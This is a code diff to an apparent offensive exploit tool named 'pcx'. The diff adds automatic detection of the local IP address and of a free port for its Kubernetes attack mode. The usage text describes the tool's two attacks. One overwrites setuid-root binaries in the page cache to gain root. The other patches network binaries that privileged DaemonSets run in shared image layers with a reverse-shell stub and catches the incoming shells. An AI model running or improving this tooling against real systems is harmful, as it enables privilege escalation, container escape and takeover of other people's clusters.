@@ -22,6 +22,7 @@
 #include <elf.h>
 #include <errno.h>
 #include <fcntl.h>
+#include <ifaddrs.h>
 #include <limits.h>
 #include <linux/if_alg.h>
 #include <net/if.h>
@@ -1574,6 +1575,38 @@ static int resolve_libc(const char *given, char *out, size_t outsz)
 
 static int local_ipv4(char *out, size_t outsz)
 {
+    struct ifaddrs *ifa = NULL;
+    char fallback[INET_ADDRSTRLEN] = "";
+    if (getifaddrs(&ifa) == 0) {
+        for (struct ifaddrs *i = ifa; i; i = i->ifa_next) {
+            if (!i->ifa_addr || i->ifa_addr->sa_family != AF_INET)
+                continue;
+            if (!(i->ifa_flags & IFF_UP))
+                continue;
+            struct sockaddr_in *sin = (struct sockaddr_in *)i->ifa_addr;
+            if (sin->sin_addr.s_addr == htonl(INADDR_LOOPBACK))
+                continue;
+            char ip[INET_ADDRSTRLEN];
+            if (!inet_ntop(AF_INET, &sin->sin_addr, ip, sizeof(ip)))
+                continue;
+            if (i->ifa_name && (strncmp(i->ifa_name, "eth", 3) == 0 ||
+                                strncmp(i->ifa_name, "ens", 3) == 0 ||
+                                strncmp(i->ifa_name, "enp", 3) == 0 ||
+                                strncmp(i->ifa_name, "wlan", 4) == 0)) {
+                snprintf(out, outsz, "%s", ip);
+                freeifaddrs(ifa);
+                return 0;
+            }
+            if (!fallback[0])
+                snprintf(fallback, sizeof(fallback), "%s", ip);
+        }
+        freeifaddrs(ifa);
+        if (fallback[0]) {
+            snprintf(out, outsz, "%s", fallback);
+            return 0;
+        }
+    }
+    /* ioctl fallback */
     struct ifreq ifr;
     const char *names[] = { "eth0", "ens3", "enp0s3", "wlan0", NULL };
     int s = socket(AF_INET, SOCK_DGRAM, 0);
@@ -1636,7 +1669,7 @@ static void probe_environment(void)
         }
         if (!cnt) printf("none (ipset/nft/xtables-* not found)");
         printf("\n");
-        printf("k8s hint             : pcx k8s --lhost <pod-ip> --lport 4444\n");
+        printf("k8s hint             : pcx k8s --backend dirtywrap   (lhost/lport auto-detected)\n");
     } else {
         printf("environment          : not kubernetes (no serviceaccount env/files)\n");
     }
@@ -2093,7 +2126,7 @@ static int cmd_k8s(int argc, char **argv)
 {
     const char *backend_opt = "auto", *lhost = NULL;
     const char *targets[K8S_MAX_TARGETS];
-    int ntargets = 0, lport = PCX_DEFAULT_PORT, max_sess = 16, restore = 0;
+    int ntargets = 0, lport = 0, max_sess = 16, restore = 0; /* lport 0 = auto free port */
     for (int i = 0; i < argc; i++) {
         if (strcmp(argv[i], "--backend") == 0 && i + 1 < argc) backend_opt = argv[++i];
         else if (strcmp(argv[i], "--lhost") == 0 && i + 1 < argc) lhost = argv[++i];
@@ -2119,10 +2152,26 @@ static int cmd_k8s(int argc, char **argv)
     }
     uint32_t ip_le = ip_to_le(lhost);
     if (!ip_le) { fprintf(stderr, "[-] bad --lhost %s\n", lhost); return 1; }
-    uint16_t port_be = port_to_be(lport);
+
+    /* bind listener before patching; lport==0 (not given) -> kernel picks a free port */
+    int lfd = socket(AF_INET, SOCK_STREAM, 0);
+    if (lfd < 0) { perror("socket"); return 1; }
+    int one = 1;
+    setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
+    struct sockaddr_in sa;
+    memset(&sa, 0, sizeof(sa));
+    sa.sin_family = AF_INET;
+    sa.sin_addr.s_addr = htonl(INADDR_ANY);
+    sa.sin_port = htons((uint16_t)lport);
+    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) { perror("bind"); close(lfd); return 1; }
+    socklen_t sl = sizeof(sa);
+    if (getsockname(lfd, (struct sockaddr *)&sa, &sl) < 0) { perror("getsockname"); close(lfd); return 1; }
+    int actual_port = ntohs(sa.sin_port);
+    if (listen(lfd, 128) < 0) { perror("listen"); close(lfd); return 1; }
+
+    uint16_t port_be = port_to_be(actual_port);
     uint8_t payload[256];
-    if (build_k8s_payload(ip_le, port_be, payload, sizeof(payload)) < 0)
-        return 1;
+    if (build_k8s_payload(ip_le, port_be, payload, sizeof(payload)) < 0) { close(lfd); return 1; }
 
     /* stale backup handling */
     if (access(K8S_BACKUP_PATH, F_OK) == 0) {
@@ -2149,6 +2198,7 @@ static int cmd_k8s(int argc, char **argv)
             unlink(K8S_BACKUP_PATH);
         } else {
             fprintf(stderr, "[-] previous k8s backup exists; run 'pcx k8s --restore' first\n");
+            close(lfd);
             return 1;
         }
     }
@@ -2164,6 +2214,7 @@ static int cmd_k8s(int argc, char **argv)
     }
     if (nlist == 0) {
         fprintf(stderr, "[-] no target binaries found (defaults: ipset/nft/xtables-*); use --target PATH\n");
+        close(lfd);
         return 1;
     }
 
@@ -2196,27 +2247,16 @@ static int cmd_k8s(int argc, char **argv)
     }
     if (kb.count == 0) {
         fprintf(stderr, "[-] no usable ELF64 targets\n");
+        close(lfd);
         return 1;
     }
 
     g_backend = choose_backend(backend_opt);
     if (!g_backend) {
         fprintf(stderr, "[-] no usable write backend for k8s\n");
+        close(lfd);
         return 1;
     }
-
-    /* bind listener before patching */
-    int lfd = socket(AF_INET, SOCK_STREAM, 0);
-    if (lfd < 0) { perror("socket"); return 1; }
-    int one = 1;
-    setsockopt(lfd, SOL_SOCKET, SO_REUSEADDR, &one, sizeof(one));
-    struct sockaddr_in sa;
-    memset(&sa, 0, sizeof(sa));
-    sa.sin_family = AF_INET;
-    sa.sin_addr.s_addr = htonl(INADDR_ANY);
-    sa.sin_port = htons((uint16_t)lport);
-    if (bind(lfd, (struct sockaddr *)&sa, sizeof(sa)) < 0) { perror("bind"); close(lfd); return 1; }
-    if (listen(lfd, 128) < 0) { perror("listen"); close(lfd); return 1; }
 
     int bfd = open(K8S_BACKUP_PATH, O_WRONLY | O_CREAT | O_TRUNC, 0600);
     if (bfd < 0 || write(bfd, &kb, sizeof(kb)) != (ssize_t)sizeof(kb)) {
@@ -2227,8 +2267,9 @@ static int cmd_k8s(int argc, char **argv)
     }
     close(bfd);
 
-    fprintf(stderr, "[*] k8s lhost=%s lport=%d backend=%s%s%s [%s%s%s] targets=%u\n",
-            lhost, lport, C_BOLD, backend_name(g_backend), C_RESET, C_CYAN, backend_cve(g_backend), C_RESET, kb.count);
+    fprintf(stderr, "[*] k8s lhost=%s lport=%d%s backend=%s%s%s [%s%s%s] targets=%u\n",
+            lhost, actual_port, lport ? "" : "(auto)", C_BOLD, backend_name(g_backend), C_RESET,
+            C_CYAN, backend_cve(g_backend), C_RESET, kb.count);
 
     int failed = 0;
     for (uint32_t i = 0; i < kb.count; i++) {
@@ -2273,8 +2314,9 @@ static void usage(void)
         "              [--no-exec] [--restore]\n"
         "              overwrite a setuid-root ELF's entry point in page cache (original LPE);\n"
         "              restores the original bytes after the spawned root shell exits\n"
-        "  pcx k8s     [--target PATH]... [--lhost IP] [--lport 4444] [--max 16]\n"
+        "  pcx k8s     [--target PATH]... [--lhost IP] [--lport PORT] [--max 16]\n"
         "              [--backend auto|dirtywrap|afalg|dirtyfrag] [--restore]\n"
+        "              --lhost defaults to this container/pod IPv4, --lport to a free port\n"
         "              patch binaries executed by privileged DaemonSets in shared image layers\n"
         "              (default: ipset, nft, xtables-legacy-multi, xtables-nft-multi) with a\n"
         "              reverse-shell stub; catches the shells and restores on quit/Ctrl+C\n"
